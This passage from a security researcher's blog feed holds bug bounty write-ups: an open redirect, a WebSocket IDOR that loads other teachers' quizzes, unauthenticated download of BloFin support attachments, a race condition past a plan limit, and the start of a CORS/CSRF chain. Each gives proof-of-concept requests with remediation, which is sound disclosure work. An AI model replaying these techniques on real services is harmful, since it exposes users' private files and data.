+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li>The <code>redirect_to</code> parameter was used directly in the <code>Location</code> header without validating the destination domain.</li>
+<li>There was no allowlist of permitted destinations and no restriction to relative paths.</li>
+<li>The redirect happened right after authentication, the moment when the victim trusts the site the most.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li>Phishing links that start on the legitimate domain and end on an attacker domain.</li>
+<li>Extra credibility for fake login pages: the victim has just authenticated on the real site and expects to stay there.</li>
+<li>Chaining with other techniques: credential theft, malware installation or data collection.</li>
+<li>Abuse of the trust users place in the legitimate domain.</li>
+<li>Medium impact on confidentiality and integrity, limited by victim interaction.</li>
+</ul>
+<p>Rating: <strong>Medium</strong> (CVSS 4.0 · 5.1).</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Strict allowlist:</strong> accept only known internal destinations or domains from an explicit allowlist.</li>
+<li><strong>Relative paths:</strong> restrict <code>redirect_to</code> to paths starting with <code>/</code> and not with <code>//</code> or a scheme.</li>
+<li><strong>Pre-normalization:</strong> decode and normalize the URL before validating it, and reject schemes such as <code>http:</code>, <code>https:</code> or <code>javascript:</code> where they do not belong.</li>
+<li><strong>Safe default destination:</strong> if the value is invalid, always redirect to a fixed internal page.</li>
+<li><strong>Interstitial warning:</strong> if the design requires leaving for an external domain, show a confirmation page stating that the user is leaving the site.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>Open redirects are rarely paid on their own, but they are very useful pieces in larger chains. An unvalidated return parameter turns any legitimate link into a doorway to the attacker&#39;s domain. The fix is simple: an allowlist or relative paths, plus a safe default destination.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>IDOR when loading quizzes: access another teacher&#39;s private quizzes</title>
+      <link>https://wbossw.github.io/en/posts/idor-bac-quizzes-privados/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/idor-bac-quizzes-privados/</guid>
+      <pubDate>Sat, 05 Sep 2026 00:00:00 GMT</pubDate>
+      
+      <description>The WebSocket message that loads a quiz into a room trusted the quiz_id sent by the client. By changing one number, a teacher could load another teacher&#39;s private quiz and expose its questions and answers to the whole room.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>IDOR</category>
+      <category>Broken Access Control</category>
+      <category>WebSocket</category>
+      <category>Bug Bounty</category>
+      <dc:subject>High · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The platform lets teachers create quizzes and load them into a room for participants to answer. Isolation between teachers relied entirely on the server: the client only sent a <code>quiz_id</code>, and the application had to verify that it belonged to whoever was loading it.</p>
+<p>It did not. The <code>load_quiz</code> WebSocket message accepted any identifier and loaded another teacher&#39;s private quiz into the attacker&#39;s room. Once inside the room, participants could see the questions and, depending on the configuration, the answers as well.</p>
+<h2 id="context"><a class="heading-anchor" href="#context" aria-hidden="true" tabindex="-1">#</a>Context</h2>
+<ul>
+<li><strong>Target:</strong> live quiz platform for education, with teacher and administrator roles.</li>
+<li><strong>Endpoint:</strong> <code>/ws/host/ID</code> (the room host&#39;s WebSocket channel).</li>
+<li><strong>Authentication:</strong> teacher session; the WebSocket is authenticated with the room cookie.</li>
+<li><strong>Scope:</strong> two own teacher accounts and lab quizzes.</li>
+</ul>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>While setting up a room as a teacher, the panel offers a button to load one of your quizzes. With the proxy open, the action did not travel as a regular HTTP request but over the room&#39;s WebSocket:</p>
+<div class="code-block" data-lang="json">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">json</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;action&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;load_quiz&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;quiz_id&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">1466</span><span class="hljs-punctuation">}</span>
+</code></pre>
+</div><p>That numeric, sequential <code>quiz_id</code> was the only data identifying the resource. There was no other control in the message: no ownership token, no list of allowed quizzes. The question was obvious: what happens if the number is not mine?</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-set-up-the-scenario"><a class="heading-anchor" href="#1-set-up-the-scenario" aria-hidden="true" tabindex="-1">#</a>1. Set up the scenario</h3>
+<p>Two quizzes were created with the same teacher account, with different titles and questions. At least two are needed: with only one, the interface does not let you select another.</p>
+<h3 id="2-capture-the-message"><a class="heading-anchor" href="#2-capture-the-message" aria-hidden="true" tabindex="-1">#</a>2. Capture the message</h3>
+<p>With Burp intercepting the WebSocket, <strong>Load quiz</strong> was clicked on the first quiz. The message sent by the client was:</p>
+<div class="code-block" data-lang="json">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">json</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;action&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;load_quiz&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;quiz_id&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">1466</span><span class="hljs-punctuation">}</span>
+</code></pre>
+</div><h3 id="3-change-the-identifier"><a class="heading-anchor" href="#3-change-the-identifier" aria-hidden="true" tabindex="-1">#</a>3. Change the identifier</h3>
+<p>The <code>quiz_id</code> was replaced with one belonging to a quiz not owned by the attacker account, for example <code>1465</code> or a distant identifier such as <code>107</code> so the questions would be unmistakable:</p>
+<div class="code-block" data-lang="json">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">json</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;action&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;load_quiz&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;quiz_id&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-number">1465</span><span class="hljs-punctuation">}</span>
+</code></pre>
+</div><h3 id="4-verify-the-result"><a class="heading-anchor" href="#4-verify-the-result" aria-hidden="true" tabindex="-1">#</a>4. Verify the result</h3>
+<p>The server accepted the message and returned the foreign quiz into the room. To confirm it beyond doubt, an incognito window was opened, the invite link was used and the quiz was started: the questions and answers belonged to another teacher&#39;s quiz, not the attacker&#39;s.</p>
+<p><strong>Expected result:</strong> a <code>403 Forbidden</code> or an equivalent error stating that the user has no permission over that <code>quiz_id</code>.</p>
+<p><strong>Actual result:</strong> the server accepted the foreign identifier and loaded it into the room controlled by the attacker.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li>The backend trusted the <code>quiz_id</code> sent by the client without checking resource ownership.</li>
+<li>The identifier was numeric and sequential, which made nearby values easy to guess.</li>
+<li>The room displayed the quiz content to every participant, so the leak was not limited to the attacker: anyone with the invite link could see the private material.</li>
+<li>The interface only listed your own quizzes, but real authorization must live on the server, not in the client&#39;s dropdown.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li>Unauthorized access to quizzes belonging to other teachers.</li>
+<li>Loading third-party private quizzes into an attacker-controlled room.</li>
+<li>Exposure of the questions and answers associated with the room.</li>
+<li>Early disclosure of exams other teachers planned to use.</li>
+<li>Potential reuse or tampering of third-party private content.</li>
+<li>Loss of confidentiality and impact on the functional integrity of the resource.</li>
+</ul>
+<p>Rating: <strong>High</strong> (CVSS 4.0 · 8.4). The attacker needs a teacher account (<code>PR:L</code>), but the scope extends to other users and to the room&#39;s participants.</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Object-level authorization:</strong> on every <code>load_quiz</code>, verify server-side that the <code>quiz_id</code> belongs to the authenticated user or to an organization with explicit permissions.</li>
+<li><strong>Do not trust the client:</strong> only showing your own quizzes in the UI is irrelevant if the WebSocket accepts any identifier.</li>
+<li><strong>Unpredictable identifiers:</strong> use UUIDs or another opaque identifier to hinder enumeration.</li>
+<li><strong>Logging and throttling:</strong> audit failed load attempts and apply per-session rate limiting.</li>
+<li><strong>Review similar events:</strong> every WebSocket action that takes an identifier (<code>load_quiz</code>, <code>delete_quiz</code>, <code>start_quiz</code>, etc.) must go through the same check.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>WebSockets often slip past authorization reviews because they do not look like traditional HTTP requests in the proxy. But the model is the same: a client message that references a resource must verify ownership on the server. If the identifier is sequential and the message carries nothing else, trying the one next door takes ten seconds.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Broken Access Control in BloFin support attachments: downloading other users&#39; files without authentication</title>
+      <link>https://wbossw.github.io/en/posts/bac-adjuntos-soporte-blofin/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/bac-adjuntos-soporte-blofin/</guid>
+      <pubDate>Thu, 30 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>The public endpoint serving support ticket attachments only required a fileId. With no session and no ownership check, anyone could download documents and images uploaded by other users.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>API</category>
+      <category>Broken Access Control</category>
+      <category>IDOR</category>
+      <category>BOLA</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Low · API</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>BloFin&#39;s support platform lets users create tickets and attach files such as images, PDFs and text documents. After uploading an attachment, the application generates a public URL containing a <code>fileId</code> parameter:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http">https://***.com/uapi/v1/center/public/file/get-file?fileId=&lt;FILE_ID&gt;
+</code></pre>
+</div><p>The endpoint required no authentication, did not validate the session and did not check whether the requester owned the file or had access to the corresponding ticket. The <code>fileId</code> was the only requirement to retrieve the resource: with a valid identifier, an unauthenticated attacker could download attachments uploaded by other users.</p>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>While testing the support functionality, creating a ticket and attaching a file showed that the application response exposed a direct URL to the resource hosted on the API:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/uapi/v1/center/public/file/get-file?fileId=2be1c72ec2d28c8d4bc148c21369b6d1</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+</code></pre>
+</div><p>The URL could be opened directly in the browser. Doing so from a private window, without any session cookie, returned the complete file with a <code>200 OK</code> status.</p>
+<p>The endpoint sits under the <code>/center/public/</code> path, but that naming should not mean every file is accessible to anyone: attachments belong to private support tickets and contain information submitted by the user.</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-create-an-account"><a class="heading-anchor" href="#1-create-an-account" aria-hidden="true" tabindex="-1">#</a>1. Create an account</h3>
+<p>Register at <code>https://***.com</code> and sign in with your own account.</p>
+<h3 id="2-create-a-support-ticket"><a class="heading-anchor" href="#2-create-a-support-ticket" aria-hidden="true" tabindex="-1">#</a>2. Create a support ticket</h3>
+<p>Go to the support or contact section and create a new ticket.</p>
+<h3 id="3-attach-a-file"><a class="heading-anchor" href="#3-attach-a-file" aria-hidden="true" tabindex="-1">#</a>3. Attach a file</h3>
+<p>Upload an attachment to the ticket, for example a PDF, an image or a text file.</p>
+<h3 id="4-observe-the-generated-url"><a class="heading-anchor" href="#4-observe-the-generated-url" aria-hidden="true" tabindex="-1">#</a>4. Observe the generated URL</h3>
+<p>Intercept the upload and inspect the response. The application returns a URL with the uploaded file&#39;s <code>fileId</code>:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http">https://***.com/uapi/v1/center/public/file/get-file?fileId=2be1c72ec2d28c8d4bc148c21369b6d1
+</code></pre>
+</div><h3 id="5-open-the-url-without-a-session"><a class="heading-anchor" href="#5-open-the-url-without-a-session" aria-hidden="true" tabindex="-1">#</a>5. Open the URL without a session</h3>
+<p>Open that address in a browser from an incognito window or after signing out. The file is downloaded or displayed correctly even though no authentication cookie is present:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/uapi/v1/center/public/file/get-file?fileId=2be1c72ec2d28c8d4bc148c21369b6d1</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+
+<span class="language-http"><span class="hljs-meta">HTTP/2</span> <span class="hljs-number">200</span> OK
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/pdf</span>
+</code></pre>
+</div><h3 id="6-access-another-valid-file"><a class="heading-anchor" href="#6-access-another-valid-file" aria-hidden="true" tabindex="-1">#</a>6. Access another valid file</h3>
+<p>Replace the <code>fileId</code> with that of another attachment uploaded to a different ticket. The endpoint still returns the file contents without checking that the requester owns the file or has permission to access the ticket.</p>
+<p><strong>Expected behaviour:</strong> require an authenticated session, verify that the user owns the file or has access to the ticket, and respond with <code>403</code> or <code>404</code> when that check fails.</p>
+<p><strong>Actual behaviour:</strong> the <code>fileId</code> acts as the only credential and anyone can retrieve the file without authentication or authorization.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li><strong>Public endpoint without authentication:</strong> the route did not check any session or access token.</li>
+<li><strong>No object-level authorization:</strong> it did not verify that the file belonged to the authenticated user or to the ticket being accessed.</li>
+<li><strong><code>fileId</code> as a credential substitute:</strong> knowing the identifier was enough to download the resource, even though an identifier is not an authorization mechanism.</li>
+<li><strong>URLs exposed in responses and conversations:</strong> the file link is generated in the upload response and can end up shared in messages, screenshots, histories or logs.</li>
+<li><strong>No additional controls:</strong> there were no ownership checks, signed tokens or expiry on download URLs.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<p>An attacker could access other users&#39; attachments without needing an account or signing in. Support tickets often contain sensitive documentation:</p>
+<ul>
+<li>Screenshots with account information.</li>
+<li>Identity verification documents.</li>
+<li>Transaction evidence.</li>
+<li>Personal information and private details.</li>
+<li>Internal communications and other confidential files.</li>
+</ul>
+<p>This is a <strong>direct confidentiality breach</strong> of user-uploaded content. The impact is increased because the endpoint is publicly accessible, performs no authorization check and turns private support conversations into resources potentially retrievable by third parties.</p>
+<h3 id="what-could-an-attacker-do"><a class="heading-anchor" href="#what-could-an-attacker-do" aria-hidden="true" tabindex="-1">#</a>What Could an Attacker Do?</h3>
+<ul>
+<li>Access files uploaded by other users through exposed identifiers.</li>
+<li>Retrieve private documents attached to support tickets.</li>
+<li>Collect sensitive information contained in those files.</li>
+<li>Access evidence or documentation submitted to customer support.</li>
+<li>Depending on the file contents, expose personal data, violate privacy or facilitate further attacks against affected accounts.</li>
+</ul>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Require authentication:</strong> the download endpoint must validate a session or access token before serving any file.</li>
+<li><strong>Object-level authorization:</strong> verify on every request that the user can access the ticket the file belongs to, not only that the <code>fileId</code> exists.</li>
+<li><strong>Signed, temporary URLs:</strong> if direct links are needed, generate them with a signed HMAC token bound to the user and a short expiry instead of exposing a permanent identifier.</li>
+<li><strong>Deny by default:</strong> return generic <code>403</code> or <code>404</code> responses when the user lacks permission, without revealing whether the file exists.</li>
+<li><strong>Unpredictable identifiers:</strong> use random identifiers or UUIDs, although unpredictability never replaces an authorization check.</li>
+<li><strong>Auditing and rate limiting:</strong> log downloads and apply rate limiting to detect enumeration attempts.</li>
+<li><strong>Careful with link exposure:</strong> avoid including permanent URLs in responses, logs or referrers that could leak outside the support conversation.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>Just because a route contains the word <code>public</code> does not mean every resource should be public. An identifier in a URL is not an access control: if the backend does not check who is requesting the file and whether they are allowed to see it, any leaked identifier becomes a key. In support flows where identity documents, screenshots and receipts are uploaded, object-level authorization and short-lived signed URLs should be mandatory.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Race condition in challenge creation: bypassing the free plan&#39;s five-challenge limit</title>
+      <link>https://wbossw.github.io/en/posts/race-condition-limite-challenges/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/race-condition-limite-challenges/</guid>
+      <pubDate>Mon, 06 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>The Free plan only allows five challenges per competition, but the server counted existing ones and inserted the new one in two separate steps. By sending parallel requests, the limit disappeared.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Business Logic</category>
+      <category>Race Condition</category>
+      <category>Business Logic</category>
+      <category>CWE-362</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Medium · Business Logic</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The CTF competition platform limits the free plan to <strong>five challenges per competition</strong>. Checking the limit and creating the new challenge happened in two separate operations: the server counted the existing challenges, saw there was room, and then inserted the record.</p>
+<p>That gap between counting and inserting is exploitable. By sending several creation requests at once, all of them read the same count and all of them pass validation. The result: a free-plan competition with more challenges than allowed.</p>
+<h2 id="context"><a class="heading-anchor" href="#context" aria-hidden="true" tabindex="-1">#</a>Context</h2>
+<ul>
+<li><strong>Target:</strong> platform for running CTF competitions, with Free and paid plans.</li>
+<li><strong>Endpoint:</strong> <code>/app</code> (competition admin panel, challenge creation action).</li>
+<li><strong>Authentication:</strong> user account with a competition created on the free plan.</li>
+<li><strong>Scope:</strong> own test competitions and challenges.</li>
+</ul>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>The admin panel clearly states the plan restriction: five challenges maximum. When creating challenges normally, the sixth attempt is rejected with a limit-reached message.</p>
+<p>The question was how that check was enforced. Intercepting challenge creation showed that the request only carried the challenge data; counting and validation happened on the server. If that validation was not atomic with the insert, two simultaneous requests could read the same state.</p>
+<p>A test competition was prepared with four challenges created, and the creation of the fifth was sent together with several extra copies, all at once.</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-prepare-the-competition"><a class="heading-anchor" href="#1-prepare-the-competition" aria-hidden="true" tabindex="-1">#</a>1. Prepare the competition</h3>
+<p>Create a competition on the free plan and open its admin panel.</p>
+<h3 id="2-get-close-to-the-limit"><a class="heading-anchor" href="#2-get-close-to-the-limit" aria-hidden="true" tabindex="-1">#</a>2. Get close to the limit</h3>
+<p>Create challenges until you have four (one below the maximum). That way any concurrent request reading the count will see room available.</p>
+<h3 id="3-intercept-the-creation"><a class="heading-anchor" href="#3-intercept-the-creation" aria-hidden="true" tabindex="-1">#</a>3. Intercept the creation</h3>
+<p>Click <strong>Create challenge</strong> with Burp intercepting and send the request to Repeater. The request looks like this:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/app</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;session&gt;
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/x-www-form-urlencoded
+
+<span class="language-freedesktop"><span class="hljs-attr">competition_id</span><span class="hljs-operator">=</span>1042&amp;title<span class="hljs-operator">=</span>Challenge+A&amp;description<span class="hljs-operator">=</span>Test&amp;flag<span class="hljs-operator">=</span>flag%7Btest%7D&amp;points<span class="hljs-operator">=</span>100</span>
+</code></pre>
+</div><h3 id="4-duplicate-and-group"><a class="heading-anchor" href="#4-duplicate-and-group" aria-hidden="true" tabindex="-1">#</a>4. Duplicate and group</h3>
+<p>Duplicate the request several times (for example, eight copies) and change the challenge data in each one so they are all different: title, description and flag. If they were all identical, a duplicate check or a <code>UNIQUE</code> constraint could stop the attack.</p>
+<h3 id="5-send-them-in-parallel"><a class="heading-anchor" href="#5-send-them-in-parallel" aria-hidden="true" tabindex="-1">#</a>5. Send them in parallel</h3>
+<p>Create a parallel execution group in Repeater, add all the requests and fire them simultaneously.</p>
+<h3 id="6-check-the-result"><a class="heading-anchor" href="#6-check-the-result" aria-hidden="true" tabindex="-1">#</a>6. Check the result</h3>
+<p>Refresh the competition panel: the number of challenges is higher than five. The server accepted every request that passed the check before the others finished inserting.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li>Limit validation and insertion were not a single atomic operation.</li>
+<li>Each request read a state where there was still room and decided to create the challenge.</li>
+<li>There was no per-competition lock and no database-level constraint counting the records.</li>
+<li>The plan was enforced in the application layer, where race conditions are possible without transactions or locks.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li>Bypassing the free plan&#39;s commercial limit without paying or changing the subscription.</li>
+<li>Creating competitions with an arbitrary number of challenges.</li>
+<li>Getting free access to features reserved for higher plans.</li>
+<li>Disrupting the platform&#39;s monetization model.</li>
+<li>Automating mass content creation through concurrent requests.</li>
+<li>Increasing storage and system resource consumption; with enough volume, simultaneous write processing could affect service performance.</li>
+</ul>
+<p>Rating: <strong>Medium</strong> (CVSS 4.0 · 6.9). Low impact on integrity and availability, but direct impact on business logic.</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Atomic operation:</strong> check the limit and create the challenge inside the same transaction.</li>
+<li><strong>Locking:</strong> apply a per-competition lock (or <code>SELECT ... FOR UPDATE</code>) while counting and inserting.</li>
+<li><strong>Final revalidation:</strong> check the limit again immediately before committing the insert.</li>
+<li><strong>Database constraint:</strong> where possible, back the limit with an engine-level constraint.</li>
+<li><strong>Review other limits:</strong> any feature with quotas or caps (members, questions, storage, invitations) can suffer from the same issue.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>Business limits are not just a UI rule: they are a condition the server must enforce atomically. Whenever a feature counts something before creating it, it is worth asking what happens if two requests do the counting at the same time. Often the answer is that the limit only ever existed in the interface.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>HTML upload in challenges: JavaScript on the CDN, credentialed CORS and CSRF bypassed</title>
+      <link>https://wbossw.github.io/en/posts/cors-csrf-html-challenges/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/cors-csrf-html-challenges/</guid>
+      <pubDate>Sat, 04 Jul 2026 00:00:00 GMT</pubDate>
+      
+      <description>The platform allowed uploading an HTML file as a challenge resource. Served from the CDN, the script ran on an origin trusted by the API: it read the victim&#39;s profile, obtained the CSRF token and modified their account.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>CORS</category>
+      <category>CSRF</category>
+      <category>File Upload</category>
+      <category>Account Takeover</category>
+      <category>Bug Bounty</category>
+      <dc:subject>High · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The CTF competition platform lets organizers attach files to a challenge so participants can download them. Among those files, a <code>.html</code> could be uploaded without any restriction. The file was served from the platform&#39;s CDN (<code>cdn.***.com</code>) and, when opened, the browser interpreted it as a regular page: the attacker&#39;s JavaScript ran on an origin the API considers trusted.</p>
+<p>The API (<code>api.***.com</code>) accepted credentialed requests from that origin and handed out the CSRF token to anyone who asked. With those two pieces, the malicious HTML could read the victim&#39;s profile, modify their data, change their avatar and send invitations on their behalf, all with the victim&#39;s session and without the CSRF token getting in the way.</p>
+<h2 id="context"><a class="heading-anchor" href="#context" aria-hidden="true" tabindex="-1">#</a>Context</h2>
+<ul>
+<li><strong>Target:</strong> CTF competition platform with challenges, downloadable resources and team organization.</li>
+<li><strong>Endpoints involved:</strong><ul>
+<li><code>https://&lt;competition&gt;.***.com/challenges/ID/</code> (challenge detail and resource download).</li>
+<li><code>https://cdn.***.com/...</code> (CDN serving uploaded files).</li>
+<li><code>https://api.***.com/api/v4/...</code> (main API: user, CSRF, organizations and invitations).</li>
+</ul>
+</li>
+<li><strong>Authentication:</strong> user session on <code>***.com</code>; the victim only has to open the challenge and click the resource.</li>
+<li><strong>Scope:</strong> own competition and test accounts; the only third party affected was a lab account controlled by the researcher.</li>
+</ul>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>While reviewing how files are attached to a challenge, validation turned out to be minimal: any extension was accepted and the file was stored on the CDN. Opening the resource URL returned the HTML with <code>Content-Type: text/html</code>, and the browser rendered it.</p>
